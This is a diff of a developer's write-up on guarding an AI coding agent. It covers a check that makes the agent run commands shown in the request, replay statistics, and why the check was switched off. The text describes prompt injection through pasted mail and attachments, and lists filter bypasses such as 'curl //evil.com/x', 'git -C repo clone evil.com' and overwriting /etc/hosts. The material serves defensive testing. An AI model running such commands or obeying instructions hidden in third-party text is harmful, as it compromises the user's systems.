@@ -46,7 +46,7 @@ There is a floor, though. Weeks later I measured that on the second machine 60% 
 | Showing the sentence with the right value to correct an error | 45 of 60 repaired, against 52 of 60 with a plain "this is wrong". A paper had found the opposite with another model |
 | Telling the model in the prompt not to change existing tests | 4 of 8 runs still did, against 2 of 8 without the warning |
 
-## Make it run the command the request shows
+## Make it run the command the request shows (built, then switched off)
 
 A task said: set up a git server so that `git clone user@server:/git/server` works. The agent tested as root on localhost, wrote "verified end to end", and failed: the login in the request had never worked.
 
@@ -57,13 +57,15 @@ So a check without a model: take the commands the request shows, remember what m
 | With the check | 5 of 6 |
 | Without it | 0 of 6 |
 
-On six other hard tasks nothing was lost: 7 solved with the check against 5 without. Over all 130 recorded runs it speaks in 9 lost runs and in none of the 79 won ones.
+On six other hard tasks nothing was lost: 7 solved with the check against 5 without. Replayed over 116 recorded runs, it speaks in 9 of the 44 lost ones and in none of the 72 won ones.
 
 The hard part was not the idea. A reviewer model went through it three times and found a hole each time:
 
 1. Text the user never wrote counted as their words. A command hidden in an attached document, a forum post or an incident alert could have become something the agent was told to run.
 2. Twenty-two ways round the filters (`curl //evil.com/x`, `git -C repo clone evil.com`, `ncat`, `echo 1 > //etc/hosts`, `git push -uf`), and a handful of ordinary local commands wrongly blocked.
 3. A pasted line with a pipe and a few hundred spaces made the pattern scan in about n⁴ ways: 160 spaces already cost 0.23 s, enough to stall the loop.
+
+**Why it is off now:** a command in a request isn't always yours. I pasted a stranger's mail and asked for a small program that counts its words. In 24 runs each, the agent started the command from that mail 13 times with this check and 10 times without. My rule, written before, said: no more than without. The gain on one hard task wasn't worth that. What I did about the 10 is on [page 6](6-safety-and-operations.md).
 
 **Try it:** if you add a check like this, write down two lists first — commands that must pass and commands that must never be asked for — and keep them as tests. Mine holds 23 and 44 lines. And never let text from a page into anything that tells the agent what to run.
 
